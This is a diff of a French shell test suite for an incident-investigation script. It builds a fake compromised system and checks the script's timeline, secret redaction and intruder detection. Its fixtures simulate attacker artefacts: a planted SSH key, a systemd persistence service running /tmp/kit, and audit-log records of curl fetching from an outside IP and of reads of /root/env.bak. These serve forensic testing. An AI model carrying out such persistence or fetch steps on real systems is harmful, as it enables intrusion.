@@ -569,15 +569,26 @@ mkdir -p "$sys/usr/local/bin" "$sys/var/backups" "$sys/tmp" "$sys/run/shhdrop-au
 printf 'a\n' >"$sys/usr/local/bin/outil-a" && touch -d "@$t1" "$sys/usr/local/bin/outil-a"
 printf 'b\n' >"$sys/etc/b.conf" && touch -d "@$t4" "$sys/etc/b.conf"
 printf 'c\n' >"$sys/var/backups/c.dat" && touch -d "@$t5" "$sys/var/backups/c.dat"
+printf 'bruit\n' >"$sys/var/log/bruit.log" && touch -d "@$t5" "$sys/var/log/bruit.log"
 printf '#!/bin/sh\necho kit\n' >"$sys/tmp/kit" && chmod 0755 "$sys/tmp/kit"
 printf 'ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIintrus intrus\n' >"$sys/home/debian/.ssh/authorized_keys"
 printf '[Service]\nExecStart=/tmp/kit\n' >"$sys/etc/systemd/system/porte.service"
 printf '%s debian SHA256:connueconnueconnueconnueconnueconnueconnue0\n%s debian SHA256:inconnueinconnueinconnueinconnueinconnue00\n' \
 	$((maintenant - 20 * 86400)) "$t2" >"$sys/var/lib/shhdrop-ssh/connexions"
 hex_piege=$(printf '/root/env.bak' | od -An -v -tx1 | tr -d ' \n' | tr a-f A-F)
+hexa() { printf '%s' "$1" | od -An -v -tx1 | tr -d ' \n' | tr a-f A-F; }
+# Arguments en hexadécimal (PROCTITLE : arguments séparés par un octet nul) : la valeur secrète doit
+# en être retirée aussi.
+hex_titre=$(printf 'curl\0--user\0%s:x' "$SMTP_USER" | od -An -v -tx1 | tr -d ' \n' | tr a-f A-F)
+gs=$(printf '\035')
 cat >"$sys/run/shhdrop-audit/audit.log" <<EOF
-type=SYSCALL msg=audit($t3.123:100): arch=c000003e syscall=59 success=yes exit=0 ppid=900 pid=901 auid=1000 uid=0 gid=0 euid=0 tty=pts0 ses=4 comm="curl" exe="/usr/bin/curl" key="commande"
+type=SYSCALL msg=audit($t3.123:100): arch=c000003e syscall=59 success=yes exit=0 ppid=900 pid=901 auid=1000 uid=0 gid=0 euid=0 tty=pts0 ses=4 comm="curl" exe="/usr/bin/curl" key="commande"${gs}AUID="debian" UID="root"
 type=EXECVE msg=audit($t3.123:100): argc=2 a0="curl" a1="http://203.0.113.9/x"
+type=PROCTITLE msg=audit($t3.123:100): proctitle=$hex_titre
+type=SYSCALL msg=audit($t6.100:103): arch=c000003e syscall=59 success=yes exit=0 ppid=900 pid=903 auid=1000 uid=0 gid=0 euid=0 tty=pts0 ses=4 comm="head" exe="/usr/bin/head" key="commande"
+type=EXECVE msg=audit($t6.100:103): argc=2 a0="head" a1="env.bak"
+type=CWD msg=audit($t6.100:103): cwd="/root"
+type=PATH msg=audit($t6.100:103): item=0 name="env.bak" inode=42 nametype=NORMAL
 type=CWD msg=audit($t3.123:100): cwd="/root"
 type=SYSCALL msg=audit($t6.200:101): arch=c000003e syscall=59 success=yes exit=0 ppid=900 pid=902 auid=1000 uid=0 gid=0 euid=0 tty=pts0 ses=4 comm="cat" exe="/usr/bin/cat" key="commande"
 type=EXECVE msg=audit($t6.200:101): argc=2 a0="cat" a1=$hex_piege
@@ -602,7 +613,8 @@ done
 modes_defaut
 rm -rf "$donnees/urgence"
 touch "$work/repere"
-lancer 'oui\n' enquete --depuis "$depuis"
+# Dossier de travail en mémoire (/run), jamais dans TMPDIR (disque) ni sous le système lu.
+TMPDIR=$sys/tmp lancer 'oui\n' enquete --depuis "$depuis"
 t=$(trace_enquete)
 e=$t/enquete.txt
 [ -s "$e" ] || ko "enquete : enquete.txt absent ($(tail -n 5 "$work/sortie"))"
@@ -620,11 +632,23 @@ n_sec=$(grep -E '^== (CHRONOLOGIE|PORTE D.ENTRÉE PROBABLE|CE QUE L.INTRUS A VU,
 # enquete_chronologie : fichiers, connexion SSH, commande d'auditd, dans l'ordre des heures ; IP gardée.
 section "$e" 1 >"$work/chrono"
 prec=0
-for m in /usr/local/bin/outil-a SHA256:inconnue "curl http://203.0.113.9/x" /etc/b.conf /var/backups/c.dat; do
+for m in /usr/local/bin/outil-a SHA256:inconnue "curl http://203.0.113.9/x"; do
 	n=$(grep -nF -- "$m" "$work/chrono" | head -n 1 | cut -d: -f1)
 	if [ -z "$n" ]; then ko "enquete_chronologie : « $m » absent"; elif [ "$n" -le "$prec" ]; then ko "enquete_chronologie : « $m » hors de l'ordre des heures"; else prec=$n; fi
 done
-grep -F -- "/etc/b.conf" "$work/chrono" | grep -qF "$(date -u -d "@$t4" '+%Y-%m-%d %H:%M:%S')" || ko "enquete_chronologie : heure de /etc/b.conf absente"
+# enquete_chrono_bruit : fichiers ordinaires (journaux, /etc/b.conf, /var/backups) hors de la
+# chronologie, dans fichiers-modifies.txt avec leur heure.
+for m in /etc/b.conf /var/backups/c.dat /var/log/bruit.log; do
+	! grep -qF -- "$m" "$work/chrono" || ko "enquete_chrono_bruit : $m dans la chronologie"
+done
+grep -F -- "/etc/b.conf" "$t/fichiers-modifies.txt" 2>/dev/null | grep -qF "$(date -u -d "@$t4" '+%Y-%m-%d %H:%M:%S')" || ko "enquete_chrono_bruit : /etc/b.conf absent de fichiers-modifies.txt"
+grep -qF /var/log/bruit.log "$t/fichiers-modifies.txt" 2>/dev/null || ko "enquete_chrono_bruit : bruit.log absent de fichiers-modifies.txt"
+# enquete_secret_hexa : valeur secrète en hexadécimal (PROCTITLE) retirée du journal copié.
+for h in "$(hexa "$SMTP_USER")" "$(hexa "$SMTP_USER" | tr A-F a-f)" "$SMTP_USER"; do
+	! grep -rqF -- "$h" "$t" || ko "enquete_secret_hexa : valeur secrète ($([ "$h" = "$SMTP_USER" ] && echo texte || echo hexa)) dans les traces"
+done
+# enquete_enriched : séparateur du format ENRICHED (0x1d) gardé dans le journal copié.
+grep -q "$gs" "$t/audit/audit.log" 2>/dev/null || ko "enquete_enriched : séparateur 0x1d retiré du journal d'audit copié"
 grep -qF 203.0.113.9 "$e" || ko "enquete_chronologie : IP absente des traces"
 ! grep -qF 203.0.113.9 "$work/sortie" || ko "enquete : IP affichée"
 r=$(dernier_rapport enquete)
@@ -657,6 +681,13 @@ grep -F "$sum_kit" "$t/empreintes.txt" 2>/dev/null | grep -qF /tmp/kit || ko "en
 [ "$(stat -c %a "$t/empreintes.txt" 2>/dev/null)" = 600 ] || ko "enquete_copies : empreintes.txt en $(stat -c %a "$t/empreintes.txt" 2>/dev/null)"
 grep -qF "$(sha256sum <"$e" | cut -d' ' -f1)" "$work/sortie" || ko "enquete : empreinte de enquete.txt non affichée"
 
+# enquete_journal : journal de journald filtré en flux, secrets retirés (texte et hexa).
+rm -rf "$donnees/urgence"
+SHH_URGENCE_JOURNALCTL="printf 'sshd: utilisateur %s ok\\n' $SMTP_USER" lancer 'oui\n' enquete --depuis "$depuis"
+j=$(trace_enquete)/journal.txt
+grep -qF 'sshd: utilisateur' "$j" || ko "enquete_journal : journal non copié"
+! grep -qF "$SMTP_USER" "$j" || ko "enquete_journal : valeur secrète dans journal.txt"
+
 # Sans aucun élément : « inconnue » (clé connue, aucun redémarrage ni mise en ligne dans la fenêtre).
 printf '%s debian SHA256:connueconnueconnueconnueconnueconnueconnue0\n%s debian SHA256:connueconnueconnueconnueconnueconnueconnue0\n' \
 	$((maintenant - 20 * 86400)) "$t2" >"$sys/var/lib/shhdrop-ssh/connexions"
@@ -671,7 +702,7 @@ rm -rf "$donnees/urgence"
 lancer 'oui\n' enquete
 e=$(trace_enquete)/enquete.txt
 grep -q "^Fenêtre : .*contrôle d'intégrité propre" "$e" || ko "enquete_fenetre : fenêtre par défaut non dite"
-! section "$e" 1 | grep -qF 'modifié : /var/backups/c.dat' || ko "enquete_fenetre : fichier d'avant le dernier contrôle propre dans la chronologie"
+! grep -qE 'modifié .*/var/backups/c\.dat' "$(trace_enquete)/fichiers-modifies.txt" || ko "enquete_fenetre : fichier d'avant le dernier contrôle propre dans fichiers-modifies.txt"
 rm -f "$sys/var/lib/shhdrop-integrite/dernier-ok"
 rm -rf "$donnees/urgence"
 
@@ -710,7 +741,7 @@ grep '^À faire' "$work/resume" | grep -qF "urgence.sh couper" || ko "enquete_en
 printf 'x\n' >"$sys2/usr/local/bin/bord" && touch -d "@$((debut2 + 600))" "$sys2/usr/local/bin/bord"
 rm -rf "$donnees/urgence"
 SHH_URGENCE_SYSTEME=$sys2 SHH_URGENCE_UPTIME='echo 2020-01-01 00:00:00' SHH_URGENCE_WHO='true' SHH_URGENCE_SS='true' \
-	SHH_URGENCE_PS='echo "1 999999 /sbin/init"' lancer 'oui\n' enquete --depuis "$depuis"
+	SHH_URGENCE_PS='echo "1 0 999999 /sbin/init"' lancer 'oui\n' enquete --depuis "$depuis"
 resume >"$work/resume"
 grep -qF "peut être plus ancien" "$work/resume" || ko "enquete_resume_debut : bord de la fenêtre non signalé"
 grep -qF -- "--depuis" "$work/resume" || ko "enquete_resume_debut : --depuis non proposé"
@@ -718,6 +749,26 @@ grep -qF -- "--depuis" "$work/resume" || ko "enquete_resume_debut : --depuis non
 grep -q "^3\..*: non" "$work/resume" || ko "enquete_encore_la : sans session, pas « non » ($(grep '^3\.' "$work/resume"))"
 grep '^À faire' "$work/resume" | grep -qF "urgence.sh couper" && ko "enquete_encore_la : couper proposé sans présence"
 rm -f "$sys2/usr/local/bin/bord"
+# enquete_ta_session : les commandes de la session qui lance l'enquête (auditd : ses=12, celle du
+# script) et les processus du script lui-même ne comptent ni comme visite ni comme présence ; un
+# processus de l'intrus, lancé pendant sa visite, toujours vivant : « oui ».
+cp "$sys2/run/shhdrop-audit/audit.log" "$work/audit2"
+v4=$((maintenant - 300)) moi1=$((maintenant - 120))
+printf 'type=SYSCALL msg=audit(%s.1:301): arch=c000003e syscall=59 success=yes auid=1000 uid=0 tty=pts1 ses=9 comm="sleep" exe="/usr/bin/sleep" key="commande"\ntype=EXECVE msg=audit(%s.1:301): argc=2 a0="sleep" a1="999"\n' "$v4" "$v4" >>"$sys2/run/shhdrop-audit/audit.log"
+printf 'type=SYSCALL msg=audit(%s.1:302): arch=c000003e syscall=59 success=yes auid=0 uid=0 tty=pts2 ses=12 comm="sudo" exe="/usr/bin/sudo" key="commande"\ntype=EXECVE msg=audit(%s.1:302): argc=3 a0="sudo" a1="/opt/shhdrop/deploy/urgence.sh" a2="enquete"\n' "$moi1" "$moi1" >>"$sys2/run/shhdrop-audit/audit.log"
+rm -rf "$donnees/urgence"
+# shellcheck disable=SC2016 # $$ et $PPID : ceux du faux ps, fils du script
+SHH_URGENCE_SYSTEME=$sys2 SHH_URGENCE_UPTIME='echo 2020-01-01 00:00:00' SHH_URGENCE_WHO='true' SHH_URGENCE_SS='true' SHH_URGENCE_SESSION='echo 12' \
+	SHH_URGENCE_PS='echo "1 0 999999 /sbin/init"; echo "4242 1 200 /tmp/.x/porte"; echo "$$ $PPID 0 faux-ps-du-script"' lancer 'oui\n' enquete --depuis "$depuis"
+resume >"$work/resume"
+grep -qF "4 visites" "$work/resume" || ko "enquete_ta_session : visites ($(grep -i visite "$work/resume" | head -n 2))"
+grep -qF "$(date -u -d "@$moi1" '+%Y-%m-%d %H:%M:%S')" "$work/resume" && ko "enquete_ta_session : ta propre commande compte dans une visite"
+grep -qF "$(date -u -d "@$v4" '+%Y-%m-%d %H:%M:%S')" "$work/resume" || ko "enquete_ta_session : fin de la 4e visite absente"
+grep -q "^3\..*: oui" "$work/resume" || ko "enquete_ta_session : processus de l'intrus vivant, pas « oui »"
+grep -qF 4242 "$work/resume" || ko "enquete_ta_session : processus de l'intrus non nommé"
+grep -qF faux-ps-du-script "$work/resume" && ko "enquete_ta_session : processus du script compté comme présence"
+grep -F 'urgence.sh enquete' "$(trace_enquete)/enquete.txt" | grep -qF 'ta session' || ko "enquete_ta_session : commande de ta session non marquée"
+cp "$work/audit2" "$sys2/run/shhdrop-audit/audit.log"
 rm -rf "$donnees/urgence"
 
 # integrite_sans_courriel : urgence.sh lance integrite.sh verifier --sans-courriel (le contrôle
